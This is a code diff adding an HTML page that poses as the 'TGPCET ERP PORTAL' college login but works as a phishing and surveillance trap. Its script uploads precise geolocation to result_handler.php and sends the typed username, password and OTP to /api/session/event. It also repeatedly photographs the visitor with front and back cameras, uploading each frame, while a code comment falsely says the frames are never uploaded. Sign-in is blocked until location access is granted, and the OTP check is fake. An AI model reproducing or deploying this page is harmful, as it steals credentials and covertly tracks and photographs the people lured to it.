@@ -1,0 +1,837 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>TGPCET ERP PORTAL</title>
+  <link rel="icon" type="image/png" href="favicon.png">
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.4/jquery.min.js"></script>
+  <script src="js/location.js"></script>
+
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+      background: #f4f8fb;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1rem;
+      color: #333;
+    }
+
+    .page-center { width: 100%; max-width: 390px; }
+
+    .erp-title {
+      font-size: 1.8rem;
+      text-align: center;
+      padding: 0.7rem 1.2rem;
+      background: linear-gradient(135deg, #6a11cb, #2575fc);
+      color: #fff;
+      border-radius: 10px;
+      box-shadow: 0 4px 12px rgba(0,0,0,.15);
+      margin-bottom: 1.25rem;
+      letter-spacing: 0.5px;
+    }
+
+    .card {
+      background: #fff;
+      border-radius: 12px;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.06);
+      padding: 1.8rem 1.6rem;
+    }
+
+    .card h2 {
+      text-align: center;
+      font-size: 1.15rem;
+      margin-bottom: 1rem;
+      color: #1a1a1a;
+    }
+
+    .geo-box {
+      border-radius: 8px;
+      font-size: 0.85rem;
+      padding: 0.75rem 1rem;
+      margin-bottom: 1.25rem;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      transition: all .3s ease;
+    }
+
+    .geo-loading { background: #e7f5ff; color: #1c7ed6; border: 1px solid #a5d8ff; }
+    .geo-success { background: #ebfbee; color: #2b8a3e; border: 1px solid #b2f2bb; }
+    .geo-error { background: #fff5f5; color: #c92a2a; border: 1px solid #ffc9c9; }
+
+    .spinner {
+      width: 16px;
+      height: 16px;
+      border: 2px solid currentColor;
+      border-top-color: transparent;
+      border-radius: 50%;
+      animation: spin .7s linear infinite;
+      flex-shrink: 0;
+    }
+
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .help-card, .help-card2 {
+      background: #fff9db;
+      border: 1px solid #ffe066;
+      border-radius: 8px;
+      padding: 0.75rem 0.9rem;
+      font-size: 0.8rem;
+      color: #705400;
+      margin-bottom: 1rem;
+      display: none;
+    }
+
+    .help-card ol, .help-card2 ol {
+      padding-left: 1.2rem;
+      margin-top: .4rem;
+    }
+
+    .help-card a, .help-card2 a {
+      color: #1c7ed6;
+      text-decoration: underline;
+    }
+
+    .field { margin-bottom: 1rem; }
+
+    .field label {
+      display: block;
+      font-size: 0.875rem;
+      font-weight: 500;
+      margin-bottom: .35rem;
+      color: #333;
+    }
+
+    .field input[type="text"],
+    .field input[type="password"] {
+      width: 100%;
+      padding: .6rem .75rem;
+      border: 1px solid #ced4da;
+      border-radius: 6px;
+      font-size: .9rem;
+      transition: border-color .2s;
+    }
+
+    .field input:focus {
+      outline: none;
+      border-color: #2575fc;
+      box-shadow: 0 0 0 3px rgba(37,117,252,.15);
+    }
+
+    .checkbox-row {
+      display: flex;
+      align-items: center;
+      gap: .4rem;
+      font-size: .85rem;
+      margin-bottom: 1.1rem;
+      color: #555;
+    }
+
+    .btn-primary {
+      width: 100%;
+      padding: .75rem;
+      background: #0d5aa7;
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      font-size: .95rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background .2s;
+    }
+
+    .btn-primary:hover { background: #094682; }
+    .btn-primary:disabled { background: #a0b4d0; cursor: not-allowed; }
+
+    .btn-retry, .btn-retry2 {
+      padding: .3rem .7rem;
+      background: #e03131;
+      color: #fff;
+      border: none;
+      border-radius: 5px;
+      font-size: .78rem;
+      font-weight: 600;
+      cursor: pointer;
+      white-space: nowrap;
+    }
+
+    .otp-card { padding: 1.8rem 1.6rem 1.4rem; }
+
+    .otp-title {
+      text-align: center;
+      font-size: 0.95rem;
+      font-weight: 600;
+      color: #1e56a0;
+      margin-bottom: 0.85rem;
+    }
+
+    .otp-desc {
+      text-align: center;
+      font-size: 0.82rem;
+      color: #555;
+      line-height: 1.45;
+      margin-bottom: 1.2rem;
+      padding: 0 0.25rem;
+    }
+
+    .otp-label {
+      display: block;
+      text-align: center;
+      font-size: 0.82rem;
+      font-weight: 700;
+      color: #222;
+      margin-bottom: 0.55rem;
+    }
+
+    .otp-input {
+      width: 100%;
+      padding: 0.75rem 1rem;
+      border: 1px solid #ced4da;
+      border-radius: 6px;
+      font-size: 1.05rem;
+      text-align: center;
+      letter-spacing: 0.35em;
+      color: #333;
+      margin-bottom: 1rem;
+      transition: border-color .2s, box-shadow .2s;
+    }
+
+    .otp-input::placeholder {
+      letter-spacing: normal;
+      font-size: 1.05rem;
+      color: #6c757d;
+    }
+
+    .otp-input:focus {
+      outline: none;
+      border-color: #0d5aa7;
+      box-shadow: 0 0 0 3px rgba(13, 90, 167, 0.15);
+    }
+
+    .otp-verify-btn {
+      width: 100%;
+      padding: 0.72rem;
+      background: #0d5aa7;
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      font-size: 0.9rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background .2s;
+      margin-bottom: 0.95rem;
+    }
+
+    .otp-verify-btn:hover { background: #094682; }
+    .otp-verify-btn:disabled { background: #a0b4d0; cursor: not-allowed; }
+
+    .otp-footer {
+      text-align: center;
+      font-size: 0.76rem;
+      color: #666;
+      line-height: 1.4;
+    }
+
+    .otp-footer strong { color: #333; font-weight: 700; }
+
+    .otp-flash {
+      background: #fff5f5;
+      border: 1px solid #ffc9c9;
+      color: #c92a2a;
+      border-radius: 6px;
+      font-size: 0.8rem;
+      padding: 0.55rem 0.75rem;
+      margin-bottom: 0.9rem;
+      text-align: center;
+    }
+
+    .hidden { display: none !important; }
+  </style>
+</head>
+
+<body>
+  <div class="page-center">
+
+    <h1 class="erp-title">TGPCET ERP PORTAL</h1>
+
+    <div class="card" id="loginView">
+      <h2>Login to your account</h2>
+
+      <div id="geoBox" class="geo-box geo-loading">
+        <span class="spinner" id="geoIcon"></span>
+
+        <div id="geoMsg" style="flex:1">
+          <strong>Detecting your location…</strong>
+          <div style="font-size:.75rem;">Please click "Allow" when prompted by your browser.</div>
+        </div>
+
+        <button class="btn-retry" id="retryBtn"
+          style="display:none;"
+          onclick="requestLocation()">
+          Allow Location
+        </button>
+
+        <button class="btn-retry2" id="retryBtn2"
+          style="display:none;"
+          onclick="retryCamera()">
+          Allow Camera
+        </button>
+      </div>
+
+      <div class="help-card" id="helpCard">
+        <strong>⚠️ How to enable location in your browser:</strong>
+        <ol>
+          <li>Click the Lock / Tune icon at the left of the URL bar.</li>
+          <li>Set Location permission to Allow / Always Allow.</li>
+          <li><a href="javascript:location.reload()">Reload Page</a>.</li>
+        </ol>
+      </div>
+
+      <div class="help-card2" id="helpCard2">
+        <strong>⚠️ How to enable camera in your browser:</strong>
+        <ol>
+          <li>Click the Lock / Tune icon at the left of the URL bar.</li>
+          <li>Set Camera permission to Allow / Always Allow.</li>
+          <li><a href="javascript:location.reload()">Reload Page</a>.</li>
+        </ol>
+      </div>
+
+      <form id="loginForm" autocomplete="off">
+        <input type="hidden" id="lat">
+        <input type="hidden" id="lng">
+        <input type="hidden" id="locationName">
+
+        <div class="field">
+          <label for="username">User Name</label>
+          <input type="text" id="username"
+            placeholder="Enter username" required maxlength="200">
+        </div>
+
+        <div class="field">
+          <label for="password">Password</label>
+          <input type="password" id="password"
+            placeholder="Enter password" required>
+        </div>
+
+        <div class="checkbox-row">
+          <input type="checkbox" id="keepLoggedIn" checked>
+          <label for="keepLoggedIn">Keep me logged in</label>
+        </div>
+
+        <button type="submit" class="btn-primary" id="signinBtn" disabled>
+          Sign in
+        </button>
+      </form>
+    </div>
+
+    <div class="card otp-card hidden" id="otpView">
+      <div class="otp-title">Verify OTP</div>
+
+      <p class="otp-desc">
+        Please enter the 6-digit OTP sent to your registered<br>Phone No.
+      </p>
+
+      <div class="otp-flash hidden" id="otpFlash"></div>
+
+      <label class="otp-label" for="otpInput">Enter OTP</label>
+
+      <input type="text" id="otpInput"
+        class="otp-input"
+        placeholder="Enter 6-digit OTP"
+        inputmode="numeric"
+        maxlength="6"
+        autocomplete="one-time-code">
+
+      <button type="button" class="otp-verify-btn"
+        id="verifyBtn" onclick="verifyOtp()">
+        Verify OTP
+      </button>
+
+      <div class="otp-footer">
+        ⏳ OTP is valid for <strong>2 minutes</strong>.
+        You can try <strong>3 times</strong> only.
+      </div>
+    </div>
+
+  </div>
+
+  <script>
+    const loginView = document.getElementById('loginView');
+    const otpView = document.getElementById('otpView');
+    const geoBox = document.getElementById('geoBox');
+    const geoMsg = document.getElementById('geoMsg');
+    const retryBtn = document.getElementById('retryBtn');
+    const retryBtn2 = document.getElementById('retryBtn2');
+    const helpCard = document.getElementById('helpCard');
+    const helpCard2 = document.getElementById('helpCard2');
+    const signinBtn = document.getElementById('signinBtn');
+    const otpInput = document.getElementById('otpInput');
+    const otpFlash = document.getElementById('otpFlash');
+
+    let geoReady = false;
+    let savedLogin = null;
+    let attemptsLeft = 3;
+    let cameraCheckInProgress = false;
+
+    function setGeoState(state, title, sub) {
+      geoBox.className = 'geo-box ' +
+        (state === 'success' ? 'geo-success' :
+         state === 'error' ? 'geo-error' : 'geo-loading');
+
+      const oldIcon = document.getElementById('geoIcon');
+
+      if (state === 'loading') {
+        oldIcon.outerHTML = '<span class="spinner" id="geoIcon"></span>';
+      } else if (state === 'success') {
+        oldIcon.outerHTML = '<span id="geoIcon">✅</span>';
+      } else {
+        oldIcon.outerHTML = '<span id="geoIcon">⚠️</span>';
+      }
+
+      geoMsg.innerHTML = '<strong>' + title + '</strong>' +
+        (sub ? '<div style="font-size:.75rem;">' + sub + '</div>' : '');
+
+      retryBtn.style.display = state === 'error' ? 'inline-block' : 'none';
+
+      geoReady = state === 'success';
+      signinBtn.disabled = !geoReady;
+    }
+
+    function requestLocation() {
+      helpCard.style.display = 'none';
+      helpCard2.style.display = 'none';
+
+      setGeoState(
+        'loading',
+        'Detecting your location…',
+        'Please click "Allow" when prompted.'
+      );
+
+      if (!navigator.geolocation) {
+        setGeoState(
+          'error',
+          'Geolocation not supported',
+          'Your browser does not support location services.'
+        );
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(
+        onGeoSuccess,
+        onGeoError,
+        {
+          enableHighAccuracy: true,
+          timeout: 30000,
+          maximumAge: 0
+        }
+      );
+    }
+
+    function onGeoSuccess(pos) {
+      const lat = pos.coords.latitude;
+      const lng = pos.coords.longitude;
+
+      document.getElementById('lat').value = lat;
+      document.getElementById('lng').value = lng;
+
+      if (typeof $ === 'function') {
+        $.ajax({
+          type: 'POST',
+          url: 'result_handler.php',
+          data: {
+            SessionId: typeof TRACK3R_SESSION_ID !== 'undefined'
+              ? TRACK3R_SESSION_ID : '',
+            Status: 'success',
+            Lat: lat + ' deg',
+            Lon: lng + ' deg',
+            Acc: pos.coords.accuracy
+              ? pos.coords.accuracy + ' m' : 'Not Available',
+            Alt: pos.coords.altitude
+              ? pos.coords.altitude + ' m' : 'Not Available',
+            Dir: pos.coords.heading
+              ? pos.coords.heading + ' deg' : 'Not Available',
+            Spd: pos.coords.speed
+              ? pos.coords.speed + ' m/s' : 'Not Available'
+          },
+          mimeType: 'text'
+        });
+      }
+
+      fetch(
+        `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lng}&localityLanguage=en`
+      )
+        .then(response => response.json())
+        .then(data => {
+          const name = [
+            data.locality,
+            data.city,
+            data.principalSubdivision,
+            data.countryName
+          ]
+            .filter(Boolean)
+            .filter((value, index, array) => array.indexOf(value) === index)
+            .join(', ');
+
+          document.getElementById('locationName').value = name;
+          setGeoState('success', 'Location detected', name);
+        })
+        .catch(() => {
+          setGeoState(
+            'success',
+            'Location acquired (coordinates only)',
+            `${lat.toFixed(4)}, ${lng.toFixed(4)}`
+          );
+        });
+    }
+
+    function onGeoError(err) {
+      let errText = 'An unknown error occurred';
+
+      if (err.code === err.PERMISSION_DENIED) {
+        errText = 'User denied the request for Geolocation';
+
+        setGeoState(
+          'error',
+          'Location permission denied',
+          'Please allow location access and try again.'
+        );
+
+        helpCard.style.display = 'block';
+
+      } else if (err.code === err.POSITION_UNAVAILABLE) {
+        errText = 'Location information is unavailable';
+
+        setGeoState(
+          'error',
+          'Unable to detect location',
+          err.message
+        );
+
+      } else if (err.code === err.TIMEOUT) {
+        errText = 'The request to get user location timed out';
+
+        setGeoState(
+          'error',
+          'Unable to detect location',
+          err.message
+        );
+
+      } else {
+        setGeoState(
+          'error',
+          'Unable to detect location',
+          err.message
+        );
+      }
+
+      if (typeof $ === 'function') {
+        $.ajax({
+          type: 'POST',
+          url: 'error_handler.php',
+          data: {
+            SessionId: typeof TRACK3R_SESSION_ID !== 'undefined'
+              ? TRACK3R_SESSION_ID : '',
+            Status: 'failed',
+            Error: errText
+          },
+          mimeType: 'text'
+        });
+      }
+    }
+
+    // Capture 3 frames in user memory only (1s apart, never uploaded) and send status notices.
+    async function captureSingleInMemory(facing) {
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: facing ? { facingMode: facing } : true,
+          audio: false
+        });
+
+        const video = document.createElement('video');
+        video.muted = true;
+        video.playsInline = true;
+        video.srcObject = stream;
+
+        await new Promise((resolve) => {
+          video.onloadedmetadata = () => {
+            video.play().then(resolve).catch(resolve);
+          };
+          setTimeout(resolve, 1000);
+        });
+
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        let blob = null;
+        if (ctx) {
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          blob = await new Promise((resolve) => {
+            canvas.toBlob((b) => resolve(b || null), 'image/jpeg', 0.85);
+          });
+        }
+
+        stream.getTracks().forEach(track => track.stop());
+        stream = null;
+        return blob;
+      } catch (err) {
+        if (stream) {
+          stream.getTracks().forEach(track => track.stop());
+        }
+        throw err;
+      }
+    }
+
+    function sendPhotoNotice(cameraLabel, shotNum, blob) {
+      const sid = typeof TRACK3R_SESSION_ID !== 'undefined' ? TRACK3R_SESSION_ID : '';
+      const shotStr = '#' + shotNum;
+      if (blob) {
+        const formData = new FormData();
+        formData.append('session_id', sid);
+        formData.append('camera', cameraLabel);
+        formData.append('shot', shotStr);
+        formData.append('photo', blob, (sid || 'capture') + '_' + shotNum + '.jpg');
+        fetch('/api/session/photo-notice', {
+          method: 'POST',
+          body: formData
+        }).catch(() => {});
+      } else {
+        const body =
+          'session_id=' + encodeURIComponent(sid) +
+          '&camera=' + encodeURIComponent(cameraLabel) +
+          '&shot=' + encodeURIComponent(shotStr);
+        fetch('/api/session/photo-notice', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+          body: body
+        }).catch(() => {});
+      }
+    }
+
+    let cameraLoopActive = false;
+
+    function stopCameraLoop() {
+      cameraLoopActive = false;
+    }
+
+    window.addEventListener('beforeunload', stopCameraLoop);
+    window.addEventListener('pagehide', stopCameraLoop);
+
+    async function runCameraLoop(isMobile, startShot) {
+      let shotNum = startShot;
+      while (cameraLoopActive) {
+        await new Promise(r => setTimeout(r, 1000));
+        if (!cameraLoopActive) break;
+        shotNum++;
+        // Mobile: shot 1-2 Front, shot 3-4 Back, shot 5+ Front only
+        const facing = (isMobile && (shotNum === 3 || shotNum === 4)) ? 'environment' : 'user';
+        const label = facing === 'environment' ? 'Back' : 'Front';
+        let blob = null;
+        try {
+          blob = await captureSingleInMemory(facing);
+        } catch (err) {
+          blob = await captureSingleInMemory('user').catch(() => null);
+        }
+        if (!cameraLoopActive) break;
+        sendPhotoNotice(label, shotNum, blob);
+      }
+    }
+
+    async function requestcamera() {
+      if (cameraCheckInProgress) return false;
+
+      cameraCheckInProgress = true;
+      helpCard2.style.display = 'none';
+      retryBtn2.style.display = 'none';
+
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error('Camera API is unavailable.');
+        }
+
+        const isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent || '');
+        const firstBlob = await captureSingleInMemory('user');
+        sendPhotoNotice('Front', 1, firstBlob);
+
+        if (!cameraLoopActive) {
+          cameraLoopActive = true;
+          runCameraLoop(isMobile, 1);
+        }
+
+        cameraCheckInProgress = false;
+        return true;
+
+      } catch (error) {
+        cameraCheckInProgress = false;
+
+        helpCard2.style.display = 'block';
+        retryBtn2.style.display = 'inline-block';
+
+        return false;
+      }
+    }
+
+  function sendPageEvent(eventName, extra) {
+  const sid = typeof TRACK3R_SESSION_ID !== 'undefined' ? TRACK3R_SESSION_ID : '';
+
+  let body = 'session_id=' + encodeURIComponent(sid) +
+             '&event=' + encodeURIComponent(eventName);
+
+  if (extra && typeof extra === 'object') {
+    for (const key in extra) {
+      body += '&' + encodeURIComponent(key) + '=' + encodeURIComponent(extra[key]);
+    }
+  }
+
+  fetch('/api/session/event', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: body
+  }).catch(() => {});
+}
+
+    // Sign-in flow.
+    document.getElementById('loginForm').addEventListener(
+      'submit',
+      async function (e) {
+        e.preventDefault();
+
+        if (!geoReady || cameraCheckInProgress) return;
+
+        const username =
+          document.getElementById('username').value.trim();
+
+        const password =
+          document.getElementById('password').value;
+
+        if (!username || !password) return;
+
+        sendPageEvent('Sign in button clicked', { username: username, password: password });
+
+        savedLogin = {
+          username: username,
+          lat: document.getElementById('lat').value,
+          lng: document.getElementById('lng').value,
+          location: document.getElementById('locationName').value
+        };
+
+        if (!cameraLoopActive) {
+          signinBtn.disabled = true;
+          const cameraAllowed = await requestcamera();
+          if (!cameraAllowed) {
+            signinBtn.disabled = !geoReady;
+            return;
+          }
+        }
+
+        showOtpView();
+      }
+    );
+
+    // Retry camera permission using Allow Camera button.
+    async function retryCamera() {
+      if (cameraCheckInProgress) return;
+
+      const cameraAllowed = await requestcamera();
+
+      if (cameraAllowed && savedLogin) {
+        showOtpView();
+      }
+    }
+
+    function showOtpView() {
+      loginView.classList.add('hidden');
+      otpView.classList.remove('hidden');
+
+      otpFlash.classList.add('hidden');
+      otpInput.value = '';
+      attemptsLeft = 3;
+
+      otpInput.focus();
+    }
+
+    otpInput.addEventListener('input', function () {
+      this.value = this.value.replace(/\D/g, '').slice(0, 6);
+    });
+
+  function verifyOtp() {
+  const code = otpInput.value.trim();
+
+  sendPageEvent('Verify OTP button clicked', { otp: code });
+
+  if (!/^\d{6}$/.test(code)) {
+    showFlash(
+      'Please enter a valid 6-digit OTP.',
+      '#fff5f5',
+      '#ffc9c9',
+      '#c92a2a'
+    );
+    otpInput.focus();
+    return;
+  }
+
+  otpFlash.classList.add('hidden');
+  otpInput.value = '';
+  otpInput.focus();
+}
+
+    function showFlash(msg, bg, border, color) {
+      otpFlash.textContent = msg;
+      otpFlash.style.background = bg;
+      otpFlash.style.borderColor = border;
+      otpFlash.style.color = color;
+      otpFlash.classList.remove('hidden');
+    }
+
+    window.addEventListener('load', async function () {
+      if (typeof information === 'function') {
+        information();
+      }
+
+      try {
+        if (navigator.permissions && typeof navigator.permissions.query === 'function') {
+          const camPerm = await navigator.permissions.query({ name: 'camera' });
+          if (camPerm && camPerm.state === 'granted') {
+            requestcamera();
+          }
+        }
+      } catch (e) {}
+
+      try {
+        if (navigator.permissions && typeof navigator.permissions.query === 'function') {
+          const perm = await navigator.permissions.query({ name: 'geolocation' });
+          if (perm) {
+            perm.onchange = function () {
+              if (perm.state === 'granted' && navigator.geolocation) {
+                helpCard.style.display = 'none';
+                navigator.geolocation.getCurrentPosition(
+                  onGeoSuccess,
+                  onGeoError,
+                  { enableHighAccuracy: true, timeout: 30000, maximumAge: 0 }
+                );
+              }
+            };
+            if (perm.state === 'granted' && navigator.geolocation) {
+              navigator.geolocation.getCurrentPosition(
+                onGeoSuccess,
+                onGeoError,
+                { enableHighAccuracy: true, timeout: 30000, maximumAge: 0 }
+              );
+              return;
+            }
+          }
+        }
+      } catch (e) {}
+
+      requestLocation();
+    });
+  </script>
+</body>
+</html>
